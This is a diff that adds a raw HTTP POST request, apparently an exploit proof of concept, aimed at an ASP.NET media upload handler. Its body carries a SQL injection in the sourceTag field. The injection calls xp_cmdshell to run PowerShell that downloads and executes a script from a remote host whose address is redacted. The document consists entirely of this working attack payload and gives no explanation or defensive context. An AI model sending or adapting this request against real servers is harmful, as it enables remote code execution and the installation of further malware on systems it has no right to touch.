@@ -1,0 +1,10 @@
+POST /ashx/Common/MediaUpload.ashx HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Content-Length: 164
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Ubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+upload=check&dasdsa=1&sourceTag=11');exec master..xp_cmdshell "sqlps IEX ((new-object net.webclient).downloadstring('http://[REDACTED]/yEpPP'))"--&field=1
